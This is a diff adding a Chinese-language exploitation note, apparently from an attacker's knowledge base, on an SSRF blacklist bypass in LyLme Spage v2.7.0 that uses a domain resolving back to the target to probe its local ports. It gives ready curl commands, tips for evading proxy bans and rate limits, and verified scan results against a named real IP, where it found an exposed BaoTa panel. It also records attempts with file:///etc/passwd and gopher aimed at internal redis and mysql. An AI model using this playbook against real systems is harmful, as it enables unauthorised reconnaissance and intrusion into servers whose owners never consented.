@@ -1,0 +1,44 @@
+# LyLme Spage SSRF：自指公网域名绕过 IP 黑名单 → 本机任意端口探测（实锤 888 宝塔面板）
+
+## 原理
+/apply/index.php 的 ssrf_validate_url 黑名单只匹配 IP/localhost 字面量（127.0.0.1、localhost、127.0.0.1.nip.io 均 → code -9）。目标自己的公网域名（解析回本机 IP）形式完全通过校验，服务端 get_head() 照抓 → 等效对本机任意端口做存活性+HTTP 内容探测（title/icon 回显）。同目标另已验证 IPv4-mapped IPv6 直穿（见条目 lylme-spage-ssrf-ipv4-mapped-ipv6-bypass），域名自指是更稳的第二路线。
+
+## 前置条件
+- 目标运行 LyLme Spage（v2.7.0 实测）
+- 无需 Cookie / 任何鉴权
+- 平台代理出口被 ban 时：`curl --noproxy '*' --resolve www.<domain>:443:<真实IP>` 直连
+- 接口限频 5 次/60s → 请求间隔 ≥20s，否则污染判据
+
+## 复现（把域名/IP 换成目标自己的）
+```bash
+BASE='curl -s --noproxy "*" --resolve www.<domain>:443:<IP>'
+
+# ① 黑名单对照（证明校验存在）
+$BASE 'https://www.<domain>/apply/index.php?url=http://127.0.0.1/'
+$BASE 'https://www.<domain>/apply/index.php?url=http://localhost/'
+$BASE 'https://www.<domain>/apply/index.php?url=http://127.0.0.1.nip.io/'
+# 预期：{"code":"-9","msg":"链接地址不合法"}
+
+# ② 自指域名绕过 + 端口探测（<domain> 解析到目标本机）
+$BASE 'https://www.<domain>/apply/index.php?url=http://<domain>:888/'
+# 开放且为 HTTP 服务 → {"code":200,"title":"403 Forbidden","icon":"http://<domain>:888/favicon.ico"}（宝塔面板安全入口页特征）
+
+$BASE 'https://www.<domain>/apply/index.php?url=http://<domain>:8888/'
+# 关闭 → {"code":404,"msg":"请求失败"}
+```
+
+## 判据
+- code=200 + title/icon 回显 = 该端口有 HTTP 服务且内容可读（宝塔 888 常见 title=403 Forbidden + favicon）
+- code=404 "请求失败" = 端口关闭/无 HTTP 响应
+- code=-9 "链接地址不合法" = 命中黑名单，换域名形式
+
+## 已验证端口结果（2026-11-12，124.222.52.161）
+- 888 → 开放，宝塔面板安全入口页（403 Forbidden）
+- 8888 / 8080 / 3306 / 22 → 关闭（404 请求失败）
+
+## 失败时的常见原因
+1. 请求太快触发限频（5次/60s）→ 间隔 ≥20s 重试
+2. 走系统代理被 ban → 必须 --noproxy + --resolve 直连真实 IP
+3. file:///etc/passwd、gopher://、dict:// 即使过了黑名单也 code 404：get_curl 只允许 CURLPROTO_HTTP|HTTPS，协议层被封死，无协议扩展面（gopher 打内网 redis/mysql 这条路走不通）
+4. 纯 IP / localhost / nip.io 形式全被 -9 拦 → 只用域名形式（自指域名、内网域名，或 IPv4-mapped IPv6 形式，见 2515）
+5. 目标站点主域 CNAME 指向 127.0.0.1 时，用 www 子域或真实入口域名
